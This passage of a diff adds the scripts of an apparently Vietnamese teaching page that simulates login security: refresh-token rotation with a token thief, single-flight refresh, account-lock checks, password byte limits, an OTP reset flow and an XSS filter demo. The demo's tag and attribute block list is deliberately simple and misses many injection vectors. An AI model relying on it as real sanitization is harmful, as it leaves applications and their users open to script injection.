+        document.getElementById('rt-rows').innerHTML = rows.map((r) => `<tr><td>#${r.id}</td><td>${r.hash}</td><td>${r.revoked || 'NULL'}</td><td>${r.revoked ? '<span class="chip chip-bad">thu hồi</span>' : '<span class="chip chip-ok">còn dùng</span>'}</td></tr>`).join('') || '<tr><td colspan="4" class="muted">Chưa có dòng nào</td></tr>'
+        document.getElementById('rt-client').textContent = client ? `${client} (#${rows.find((r) => r.raw === client)?.id})` : '—'
+        document.getElementById('rt-thief').textContent = thief ? `${thief} (#${rows.find((r) => r.raw === thief)?.id})` : '—'
+        document.getElementById('rt-log').innerHTML = rlog.slice(-8).join('<br>')
+      }
+      document.querySelectorAll('[data-rt]').forEach((b) => (b.onclick = async () => {
+        const a = b.dataset.rt
+        if (a === 'reset') { rows = []; client = thief = null; seq = 0; rlog = [] }
+        if (a === 'login') { client = await issue(); rlog.push(`<span class="ok">Đăng nhập: cấp token #${seq}</span>`) }
+        if (a === 'refresh') { if (!client) rlog.push('<span class="warn">Chưa đăng nhập</span>'); else { client = await serverRefresh(client, 'Người dùng'); if (!client) rlog.push('<span class="bad">→ Người dùng bị đăng xuất, phải đăng nhập lại</span>') } }
+        if (a === 'steal') { if (client) { thief = client; rlog.push(`<span class="warn">Kẻ trộm copy được token #${rows.find((r) => r.raw === client).id}</span>`) } }
+        if (a === 'thief') { if (!thief) rlog.push('<span class="warn">Kẻ trộm chưa có token</span>'); else { const got = await serverRefresh(thief, 'Kẻ trộm'); thief = got; if (got) rlog.push('<span class="warn">Kẻ trộm lấy được phiên! (người dùng thật sẽ bị phát hiện ở lần refresh sau)</span>') } }
+        if (a === 'logout') { if (client) { const h = hex(await sha('SHA-256', client)).slice(0, 20) + '…'; const r = rows.find((x) => x.hash === h); if (r && !r.revoked) r.revoked = tnow() + ' (logout)'; rlog.push('Đăng xuất: thu hồi token hiện tại'); client = null } }
+        drawRt()
+      }))
+      drawRt()
+
+      // ---------- Single flight ----------
+      document.getElementById('sf-run').onclick = () => {
+        const on = document.getElementById('sf-mode').value === 'on'
+        const L = ['<span class="dim">t=0ms  3 request song song: /me/learning-plan, /me/dashboard, /vocab/overview → cả 3 nhận 401</span>']
+        if (on) {
+          L.push('t=1ms  /me/learning-plan gọi requestTokenRefresh() → tạo activeRefresh, POST /auth/refresh (token #1)')
+          L.push('t=2ms  /me/dashboard gọi requestTokenRefresh() → <b>đã có activeRefresh → chờ chung</b>')
+          L.push('t=2ms  /vocab/overview → chờ chung')
+          L.push('<span class="ok">t=80ms máy chủ: thu hồi #1, cấp #2 → cả 3 nhận phiên mới</span>')
+          L.push('<span class="ok">t=81ms gửi lại 3 request với access token mới → 200 ×3</span>')
+          L.push('<span class="ok">Kết quả: 1 lần refresh, người dùng không thấy gì.</span>')
+        } else {
+          L.push('t=1ms  /me/learning-plan → POST /auth/refresh (token #1)')
+          L.push('t=1ms  /me/dashboard → POST /auth/refresh (token #1)')
+          L.push('t=1ms  /vocab/overview → POST /auth/refresh (token #1)')
+          L.push('<span class="ok">t=80ms request A thắng: thu hồi #1, cấp #2</span>')
+          L.push('<span class="bad">t=82ms request B đưa token #1 (đã thu hồi) → máy chủ tưởng bị trộm → thu hồi TẤT CẢ (#2 cũng chết)</span>')
+          L.push('<span class="bad">t=83ms request C → 401</span>')
+          L.push('<span class="bad">Kết quả: người dùng bị đăng xuất oan.</span>')
+        }
+        document.getElementById('sf-log').innerHTML = L.join('<br>')
+      }
+      document.getElementById('sf-run').click()
+
+      // ---------- Mỗi request ----------
+      const mr = () => {
+        const m = Number(document.getElementById('mr-t').value), on = document.getElementById('mr-on').value === '1'
+        const at = `9:${String(55 + m).padStart(2, '0')}`.replace(/9:(6\d|7\d)/, (_, x) => `10:${String(x - 60).padStart(2, '0')}`)
+        const locked = m >= 5, expired = m >= 15
+        let res
+        if (expired) res = '<span class="chip chip-bad">401</span> Token đã quá 15 phút (hết hạn lúc 10:10). Refresh cũng bị từ chối vì tài khoản LOCKED.'
+        else if (!locked) res = '<span class="chip chip-ok">200</span> Chưa bị khóa, mọi thứ bình thường.'
+        else if (on) res = '<span class="chip chip-bad">401</span> Chữ ký và hạn token vẫn đúng, nhưng OnTokenValidated thấy Status = LOCKED → chặn <b>ngay</b>.'
+        else res = '<span class="chip chip-warn">200 😱</span> Tài khoản đã bị khóa nhưng token còn hạn nên vẫn dùng được tới 10:10.'
+        document.getElementById('mr-out').innerHTML = `Gọi API lúc <b>${at}</b> ${locked ? '(đã bị khóa từ 10:00)' : ''} → ${res}`
+      }
+      document.getElementById('mr-t').oninput = mr
+      document.getElementById('mr-on').onchange = mr
+      mr()
+
+      // ---------- Password bytes ----------
+      const pw = () => {
+        const v = document.getElementById('pw').value
+        const chars = [...v]
+        document.getElementById('pw-bytes').innerHTML = chars.map((c) => { const n = utf8(c).length; return `<span data-n="${n}" title="${n} byte">${esc(c)}<sub>${n}</sub></span>` }).join('')
+        const bytes = utf8(v).length
+        let msg
+        if (v.length < 6) msg = '<span class="chip chip-bad">400 VALIDATION_ERROR</span> Dưới 6 ký tự ([MinLength(6)] trong DTO).'
+        else if (bytes > 72) msg = `<span class="chip chip-bad">PASSWORD_TOO_LONG</span> ${v.length} ký tự nhưng ${bytes} byte &gt; 72.`
+        else msg = `<span class="chip chip-ok">Hợp lệ</span> ${v.length} ký tự = ${bytes}/72 byte.`
+        document.getElementById('pw-out').innerHTML = msg
+      }
+      document.getElementById('pw').oninput = pw
+      pw()
+
+      // ---------- OTP ----------
+      let t = 0, otp = null, otpAt = null, lastSend = null, attempts = 0, used = false
+      const ol = []
+      const drawOtp = () => {
+        document.getElementById('otp-clock').textContent = `t = ${t} s`
+        document.getElementById('otp-log').innerHTML = ol.slice(-8).join('<br>')
+        document.getElementById('otp-mailbox').textContent = otp && document.getElementById('otp-mail').value === 'ok' ? `📧 Hộp thư: mã ${otp}` : ''
+      }
+      document.getElementById('otp-send').onclick = () => {
+        const has = document.getElementById('otp-mail').value === 'ok'
+        if (!has) ol.push('<span class="ok">200 "Nếu email tồn tại, mã đã được gửi"</span> <span class="dim">(thật ra không gửi gì — chống dò email)</span>')
+        else if (lastSend !== null && t - lastSend < 60) ol.push(`<span class="bad">429 OTP_COOLDOWN — còn ${60 - (t - lastSend)} giây</span>`)
+        else {
+          otp = String(Math.floor(100000 + Math.random() * 900000)); otpAt = t; lastSend = t; attempts = 0; used = false
+          ol.push(`<span class="ok">200 — tạo OTP mới, lưu SHA-256, gửi email. Hết hạn lúc t = ${t + 300} s</span>`)
+        }
+        drawOtp()
+      }
+      document.getElementById('otp-ff').onclick = () => { t += 30; drawOtp() }
+      document.getElementById('otp-try').onclick = () => {
+        const v = document.getElementById('otp-in').value.trim()
+        if (!otp || used || t - otpAt >= 300) ol.push('<span class="bad">OTP_EXPIRED_OR_NOT_FOUND</span>')
+        else if (attempts >= 5) ol.push('<span class="bad">OTP_MAX_ATTEMPTS_EXCEEDED — phải xin mã mới</span>')
+        else if (v !== otp) { attempts++; ol.push(`<span class="warn">INVALID_OTP (sai lần ${attempts}/5)</span>`) }
+        else { used = true; ol.push('<span class="ok">✓ Đổi mật khẩu thành công, OTP đánh dấu đã dùng, thu hồi mọi refresh token</span>') }
+        drawOtp()
+      }
+      document.getElementById('otp-mail').onchange = drawOtp
+      drawOtp()
+
+      // ---------- XSS ----------
+      const FORBID = new Set(['SCRIPT', 'STYLE', 'FORM', 'IFRAME', 'OBJECT', 'EMBED'])
+      function purify(html) {
+        const doc = new DOMParser().parseFromString(`<body>${html}</body>`, 'text/html')
+        const removed = []
+        doc.body.querySelectorAll('*').forEach((el) => {
+          if (FORBID.has(el.tagName)) { removed.push(`thẻ &lt;${el.tagName.toLowerCase()}&gt;`); el.remove(); return }
+          ;[...el.attributes].forEach((a) => {
+            const bad = /^on/i.test(a.name) || a.name === 'style' || (/^(href|src)$/i.test(a.name) && /^\s*javascript:/i.test(a.value))
+            if (bad) { removed.push(`${a.name}="${esc(a.value.slice(0, 30))}${a.value.length > 30 ? '…' : ''}"`); el.removeAttribute(a.name) }
+          })
+        })
+        return { html: doc.body.innerHTML, removed }
+      }
+      const xss = () => {
+        const { html, removed } = purify(document.getElementById('xss-in').value)
+        document.getElementById('xss-out').textContent = html
+        document.getElementById('xss-view').srcdoc = `<meta charset="utf-8"><body style="font-family:sans-serif;font-size:14px">${html}</body>`
+        document.getElementById('xss-removed').innerHTML = removed.length ? '🧹 Đã gỡ: ' + removed.map((r) => `<span class="chip chip-bad">${r}</span>`).join(' ') : 'Không có gì nguy hiểm.'
+      }
+      document.getElementById('xss-in').oninput = xss
+      xss()
+    })
+  </script>
+</body>
+</html>
